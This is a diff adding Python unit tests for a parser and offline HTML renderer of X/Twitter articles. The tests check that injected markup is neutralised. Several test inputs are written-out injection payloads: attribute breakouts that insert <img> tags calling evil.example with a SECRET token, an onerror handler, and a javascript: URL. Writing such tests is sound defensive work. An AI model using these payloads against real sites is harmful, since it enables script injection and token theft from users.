@@ -18,6 +18,14 @@ def tweet(**values):
             'created_at':'2026-10-13T00:00:00+00:00','user':{'screen_name':'fixture','protected':False},
             'mediaDetails':[],**values}
 
+def atomic_article(kind,data,media=None):
+    return {'rest_id':ARTICLE,'title':'Article','content_state':{'blocks':[{
+        'key':'a','type':'atomic','text':' ','data':{},'inlineStyleRanges':[],
+        'entityRanges':[{'offset':0,'length':1,'key':0}]}],
+        'entityMap':[{'key':'0','value':{'type':kind,'data':data}}]},'media_entities':media or []}
+
+def attached(article):return encoded(tweet(article={'article_results':{'result':article}}))
+
 class XContentTests(unittest.TestCase):
     def api(self,name):
         fn=getattr(x,name,None);self.assertTrue(callable(fn),'Missing X content API: '+name);return fn
@@ -82,6 +90,97 @@ class XContentTests(unittest.TestCase):
         article={'content':{'blocks':[],'entityMap':[]},'media_entities':[]}
         with self.assertRaisesRegex(ValueError,'article_renderer_deadline'):
             render_article(article,[],deadline=time.monotonic()-1)
+
+    def test_variant_url_injection_never_becomes_markup_or_a_missing_id(self):
+        payload='https://video.twimg.com/v.mp4"></source></video><img src="https://evil.example/a?token=SECRET"><video><source src="'
+        media=[{'media_id':'media1','media_info':{'__typename':'ApiVideo','variants':[{'url':payload}]}}]
+        raw=attached(atomic_article('MEDIA',{'mediaItems':[{'mediaId':'media1'}]},media))
+        p=self.api('parse_original')(raw,ID)
+        md=self.api('to_markdown')(p);out=self.api('render_offline')(p,{})
+        for result in (md,out['html'],str(out['missing_asset_ids'])):
+            self.assertNotIn('evil.example',result);self.assertNotIn('SECRET',result)
+            self.assertNotIn('https://video.twimg.com',result)
+        self.assertTrue(all('/' not in value and '?' not in value for value in out['missing_asset_ids']))
+        self.assertEqual(self.api('original_completeness')(raw,ID)['text']['status'],'partial')
+
+    def test_tweet_entity_id_injection_is_not_rendered_as_html_or_a_link(self):
+        payload='1000000000000000003"><img src="https://evil.example/t?token=SECRET"><a href="'
+        raw=attached(atomic_article('TWEET',{'tweetId':payload}))
+        p=self.api('parse_original')(raw,ID)
+        md=self.api('to_markdown')(p);out=self.api('render_offline')(p,{})
+        self.assertNotIn('evil.example',md+out['html']+str(out['missing_asset_ids']))
+        self.assertNotIn('SECRET',md+out['html']+str(out['missing_asset_ids']))
+        self.assertEqual(self.api('original_completeness')(raw,ID)['text']['status'],'partial')
+
+    def test_normal_video_and_tweet_entities_use_safe_known_references(self):
+        from lxml import html
+        media=[{'media_id':'media1','media_info':{'__typename':'ApiVideo','variants':[{'url':'https://video.twimg.com/clip/video.mp4'}]}}]
+        p=self.api('parse_original')(attached(atomic_article('MEDIA',{'mediaItems':[{'mediaId':'media1'}]},media)),ID)
+        out=self.api('render_offline')(p,{'article_video_1':'assets/video.mp4'})
+        self.assertEqual(html.fromstring(out['html']).xpath('.//video/@src'),['assets/video.mp4'])
+        p=self.api('parse_original')(attached(atomic_article('TWEET',{'tweetId':'1000000000000000003'})),ID)
+        md=self.api('to_markdown')(p)
+        self.assertIn('https://twitter.com/i/status/1000000000000000003',md)
+
+    def test_empty_article_unknown_entity_and_missing_key_are_partial(self):
+        empty={'rest_id':ARTICLE,'title':'Title only','content_state':{'blocks':[],'entityMap':[]},'media_entities':[]}
+        unknown=atomic_article('FUTURE_WIDGET',{'url':'https://evil.example/a?token=SECRET'})
+        missing=atomic_article('TWEET',{'tweetId':'1000000000000000003'});missing['content_state']['entityMap']=[]
+        for article in (empty,unknown,missing):
+            raw=attached(article);c=self.api('original_completeness')(raw,ID)
+            self.assertEqual(c['text']['status'],'partial')
+            self.assertEqual(c['text']['observed'],1)
+            self.assertIsNone(c['text']['expected'])
+            self.assertTrue(any(reason.startswith('article_') for reason in c['missing_reasons']))
+
+    def test_truncated_quote_requires_a_complete_note_text(self):
+        quoted={'id_str':'1000000000000000003','text':'TRUNCATED_QUOTE','isTruncated':True,'mediaDetails':[]}
+        raw=encoded(tweet(quoted_tweet=quoted));p=self.api('parse_original')(raw,ID)
+        self.assertIsNone(p['quote']);self.assertNotIn('TRUNCATED_QUOTE',self.api('to_markdown')(p))
+        self.assertEqual(self.api('original_completeness')(raw,ID)['text']['status'],'partial')
+        quoted['note_tweet']={'note_tweet_results':{'result':{'text':'COMPLETE_QUOTE_TAIL'}}}
+        p=self.api('parse_original')(encoded(tweet(quoted_tweet=quoted)),ID)
+        self.assertEqual(p['quote']['text'],'COMPLETE_QUOTE_TAIL')
+        quoted['note_tweet']['note_tweet_results']['result']['isTruncated']=True
+        self.assertIsNone(self.api('parse_original')(encoded(tweet(quoted_tweet=quoted)),ID)['quote'])
+
+    def test_other_nontext_url_sinks_are_projected_or_rejected(self):
+        payload='https://video.twimg.com/v.mp4"><img src="https://evil.example/x?token=SECRET">'
+        cases=[{'__typename':'ApiVideo','video_info':{'variants':[{'url':payload}]}},
+               {'__typename':'ApiVideo','media_url_https':payload},
+               {'__typename':'ApiImage','original_img_url':payload}]
+        for info in cases:
+            media=[{'media_id':'media1','media_info':info}]
+            raw=attached(atomic_article('MEDIA',{'mediaItems':[{'mediaId':'media1'}]},media))
+            p=self.api('parse_original')(raw,ID)
+            combined=self.api('to_markdown')(p)+str(self.api('render_offline')(p,{}))
+            self.assertNotIn('evil.example',combined);self.assertNotIn('SECRET',combined)
+
+    def test_unknown_link_entities_and_title_markup_cannot_make_active_nodes(self):
+        from lxml import html
+        article={'rest_id':ARTICLE,'title':'<img src="https://evil.example/title" onerror="throw 1">',
+            'content_state':{'blocks':[{'key':'a','type':'unstyled','text':'LINK_LABEL',
+                'inlineStyleRanges':[],'entityRanges':[],
+                'data':{'urls':[{'fromIndex':0,'toIndex':10,'text':'javascript:throw(1)'}],
+                        'mentions':[{'fromIndex':0,'toIndex':10,'text':'x"><img src="https://evil.example/m?token=SECRET">'}]}}],
+                'entityMap':[]},'media_entities':[]}
+        raw=attached(article);p=self.api('parse_original')(raw,ID)
+        out=self.api('render_offline')(p,{})
+        tree=html.fromstring(out['html'])
+        self.assertEqual(tree.xpath('.//img|.//script|.//*[@onerror]'),[])
+        self.assertNotIn('SECRET',self.api('to_markdown')(p)+str(out['missing_asset_ids']))
+        self.assertEqual(self.api('original_completeness')(raw,ID)['text']['status'],'partial')
+
+    def test_normal_image_and_markdown_entities_keep_known_content(self):
+        from lxml import html
+        media=[{'media_id':'media1','media_info':{'__typename':'ApiImage','original_img_url':'https://pbs.twimg.com/media/image.jpg'}}]
+        raw=attached(atomic_article('MEDIA',{'mediaItems':[{'mediaId':'media1'}]},media))
+        p=self.api('parse_original')(raw,ID)
+        out=self.api('render_offline')(p,{'article_image_1':'assets/image.jpg'})
+        self.assertEqual(html.fromstring(out['html']).xpath('.//img/@src'),['assets/image.jpg'])
+        self.assertEqual(self.api('original_completeness')(raw,ID)['text']['status'],'complete')
+        raw=attached(atomic_article('MARKDOWN',{'markdown':'```python\nprint("CODE_TAIL")\n```'}))
+        self.assertIn('CODE_TAIL',self.api('to_markdown')(self.api('parse_original')(raw,ID)))
 
     def test_actual_article_renderer_cannot_release_active_or_remote_user_html(self):
         from lxml import html
